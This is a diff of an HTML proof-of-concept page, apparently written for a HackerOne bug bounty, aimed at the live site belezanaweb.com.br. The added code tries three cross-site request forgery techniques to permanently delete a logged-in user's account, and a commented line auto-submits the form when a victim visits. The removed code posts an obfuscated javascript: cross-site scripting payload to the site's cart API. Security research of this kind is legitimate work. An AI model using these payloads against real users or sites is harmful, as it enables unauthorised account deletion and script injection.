@@ -1,26 +1,86 @@
-
-
 <!DOCTYPE html>
-<html>
+<!--
+  PoC CSRF - Exclusao de conta (DELETE /minha-conta/api/customers/me)
+  Alvo: www.belezanaweb.com.br  (in scope - Grupo Boticario BBP / HackerOne)
+  Pesquisador: HackerOne-lorenzomoulin
+
+  COMO USAR:
+    1. Logue no navegador com uma CONTA-VITIMA DE TESTE (nao reutilize uma conta que
+       voce queira manter - a exclusao e irreversivel).
+    2. Em OUTRA aba do MESMO navegador, abra este arquivo (file:// ou hospede em
+       http(s)://seu-dominio para simular o atacante cross-site de verdade).
+    3. Clique em cada botao e observe o painel de resultado + a aba Network.
+
+  O QUE VOCE DEVE OBSERVAR (hipotese atual):
+    - Tecnica A (fetch DELETE): o navegador dispara preflight OPTIONS, recebe 403
+      sem headers CORS e NAO envia o DELETE. Erro de CORS no console.
+    - Tecnicas B/C (form POST + method override): por serem cross-site e o cookie de
+      sessao 'store.sid' ser SameSite=Lax, o navegador NAO envia o cookie -> request
+      chega sem sessao -> conta NAO e excluida.
+    Se QUALQUER uma excluir a conta, o achado e valido e deve ser reportado.
+-->
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<title>PoC CSRF - belezanaweb account deletion</title>
+<style>
+  body{font-family:system-ui,Arial,sans-serif;max-width:760px;margin:40px auto;padding:0 16px;line-height:1.5}
+  h1{font-size:20px} h2{font-size:15px;margin-top:28px}
+  button{padding:10px 16px;margin:6px 0;cursor:pointer;font-size:14px}
+  .warn{background:#fff3cd;border:1px solid #ffecb5;padding:10px 14px;border-radius:6px}
+  pre{background:#111;color:#0f0;padding:12px;border-radius:6px;white-space:pre-wrap;word-break:break-all}
+  code{background:#eee;padding:1px 4px;border-radius:3px}
+</style>
+</head>
 <body>
-<button id="go">Enviar</button>
+<h1>PoC CSRF &mdash; exclusao de conta</h1>
+<p class="warn"><b>Atencao:</b> cada tecnica, se funcionar, <b>exclui permanentemente</b> a conta logada.
+Use apenas uma conta-vitima de teste.</p>
+<p>Alvo: <code>DELETE https://www.belezanaweb.com.br/minha-conta/api/customers/me</code></p>
+
+<!-- ============ TECNICA A: fetch() DELETE cross-origin ============ -->
+<h2>A) fetch() DELETE com credenciais (testa preflight + CORS)</h2>
+<button onclick="tecnicaA()">Disparar fetch DELETE</button>
+<pre id="outA">aguardando...</pre>
+
+<!-- ============ TECNICA B: form POST + _method no corpo ============ -->
+<h2>B) Form auto-POST com <code>_method=DELETE</code> no corpo (simple request, sem preflight)</h2>
+<button onclick="document.getElementById('formB').submit()">Enviar form B</button>
+<form id="formB" action="https://www.belezanaweb.com.br/minha-conta/api/customers/me"
+      method="POST" enctype="application/x-www-form-urlencoded" target="sinkB">
+  <input type="hidden" name="_method" value="DELETE">
+</form>
+<iframe name="sinkB" style="display:none"></iframe>
+
+<!-- ============ TECNICA C: form POST + _method na query ============ -->
+<h2>C) Form auto-POST com <code>?_method=DELETE</code> na query</h2>
+<button onclick="document.getElementById('formC').submit()">Enviar form C</button>
+<form id="formC" action="https://www.belezanaweb.com.br/minha-conta/api/customers/me?_method=DELETE"
+      method="POST" enctype="text/plain" target="sinkC">
+  <input type="hidden" name="x" value="1">
+</form>
+<iframe name="sinkC" style="display:none"></iframe>
 
 <script>
-document.getElementById('go').addEventListener('click', async () => {
-  try {
-   const r = await fetch('https://www.belezanaweb.com.br/api/carts/my/items?multi=true&html=true&partial=cart-summary&pageName=VITRINE', {           // a mesma URL do action
-  method: 'POST',
-  headers: { 'Content-Type': 'application/json' },
-  body: JSON.stringify([{"quantity":1,"product":{"sku":"48199","name":"<a href=\"j&Tab;a&Tab;v&Tab;asc&NewLine;ri&Tab;pt&colon;&lpar;a&Tab;l&Tab;e&Tab;r&Tab;t&Tab;&Tab;oi&Tab;&rpar;\">X</a> ","slugName":"wella-professionals-oil-reflections-light-oleo-capilar-100ml","imageObjects":[{"medium":"https://cdn.gbmedia.com.br/images/w_100,f_auto,fl_progressive,q_auto:eco/v1/imagens/product/48199/d0699937-ed60-4f09-8656-0118ad4aa479-or-oil-reflections-light-100ml.png%22"}],"priceSpecification":{"price":109.9,"maxPrice":295.9}},"seller":{"id":"beleza","name":"Beleza na Web","tag":"BLZ","deliveryProvider":{}},"commitmentLocation":"BLZ"}]),
-  credentials: 'include'                      // envia cookies (sessão)
-});
-
-// mostrar a resposta como se fosse navegação (opção 2a)
-window.open(URL.createObjectURL(await r.blob()));
-  } catch (err) {
-    console.error('falhou:', err);   // erros de CORS e de rede aparecem aqui
+async function tecnicaA(){
+  const out = document.getElementById('outA');
+  out.textContent = 'enviando...';
+  try{
+    const r = await fetch('https://www.belezanaweb.com.br/minha-conta/api/customers/me', {
+      method: 'DELETE',
+      credentials: 'include',          // envia cookies da sessao (se SameSite permitir)
+      headers: {'X-Bug-Bounty': 'HackerOne-lorenzomoulin'}
+    });
+    out.textContent = 'Resposta recebida!\nstatus: ' + r.status + '\n' +
+                      'Se chegou aqui com 200/204, o DELETE foi aceito cross-origin.';
+  }catch(e){
+    out.textContent = 'Bloqueado pelo navegador (esperado):\n' + e +
+      '\n\nIsso indica preflight/CORS barrando o request. Veja o console/Network.';
   }
-});
+}
+/* Para simular o atacante real (vitima so precisa VISITAR a pagina), descomente:
+   window.addEventListener('load', ()=> document.getElementById('formB').submit());
+*/
 </script>
 </body>
 </html>
